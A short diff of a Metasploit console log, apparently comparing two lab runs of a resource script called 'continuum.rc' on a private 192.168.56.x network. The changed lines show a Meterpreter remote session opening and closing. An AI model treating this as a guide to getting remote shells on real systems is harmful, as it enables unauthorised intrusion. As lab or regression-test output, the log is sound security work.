@@ -1,5 +1,5 @@
 msf_rc=0 (continuum)
-[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:38863) at 2026-12-26 13:57:48 -0500
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:44753) at 2026-12-26 15:09:42 -0500
 --- continuum full log tail
 stty: 'standard input': Inappropriate ioctl for device
 stty: 'standard input': Inappropriate ioctl for device
@@ -9,7 +9,7 @@ stty: 'standard input': Inappropriate ioctl for device
 [4mmeterpreter[0m > stty: 'standard input': Inappropriate ioctl for device
 [*] Shutting down session: 1
 
-[*] 192.168.56.20 - Meterpreter session 1 closed.  Reason: Died
+[*] 192.168.56.20 - Meterpreter session 1 closed.  Reason: User exit
 resource (/tmp/p2/continuum.rc)> sleep 30
 resource (/tmp/p2/continuum.rc)> sessions -l
 
